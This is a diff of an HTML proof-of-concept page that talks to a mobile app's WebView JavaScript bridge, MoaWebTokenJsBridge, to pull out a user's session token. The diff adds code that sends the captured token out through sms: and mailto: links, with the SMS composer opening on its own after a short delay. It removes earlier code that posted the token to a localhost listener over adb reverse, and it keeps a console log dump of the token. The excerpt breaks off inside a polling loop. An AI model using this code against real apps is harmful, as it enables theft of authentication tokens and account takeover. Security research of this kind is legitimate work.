@@ -1,20 +1,21 @@
 <!doctype html>
 <html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>PoC reveal (samarl3)</title>
-<style>body{font:13px monospace;padding:12px}textarea{width:100%;height:260px}</style></head>
+<style>body{font:14px monospace;padding:12px}textarea{width:100%;height:180px}button{font-size:20px;padding:16px;width:100%;margin:8px 0}</style></head>
 <body>
 <h3 id="s">waiting for token…</h3>
-<p>Select-all + copy the box below if needed.</p>
+<button id="go">EXPORT → SMS</button>
+<button id="go2">EXPORT → MAIL</button>
 <textarea id="t" readonly></textarea>
 <script>
 function got(tok){
   document.getElementById('s').textContent = 'TOKEN len=' + tok.length;
   var ta = document.getElementById('t'); ta.value = tok;
-  try { ta.focus(); ta.select(); ta.setSelectionRange(0, tok.length); } catch(e){}
-  // channel 1: WebView console -> logcat
+  var enc = encodeURIComponent(tok);
+  document.getElementById('go').onclick  = function(){ location.href = 'sms:?body=' + enc; };
+  document.getElementById('go2').onclick = function(){ location.href = 'mailto:?subject=t&body=' + enc; };
+  // also try auto-open the SMS composer (native EditText, exactly readable)
+  setTimeout(function(){ try{ location.href = 'sms:?body=' + enc; }catch(e){} }, 1200);
   try { console.log('VIPTOKDUMP_START' + tok + 'VIPTOKDUMP_END'); } catch(e){}
-  // channel 2: localhost listener via adb reverse (works only if cleartext-to-localhost allowed)
-  try { fetch('http://127.0.0.1:8099/t', {method:'POST', body: tok}); } catch(e){}
-  try { var x = new XMLHttpRequest(); x.open('POST','http://127.0.0.1:8099/t', true); x.send(tok); } catch(e){}
 }
 try { window.MoaWebTokenJsBridge.onClientReady('VIP_SHOP_PAGE_READY_ACK'); } catch(e){}
 var n = 0, iv = setInterval(function(){
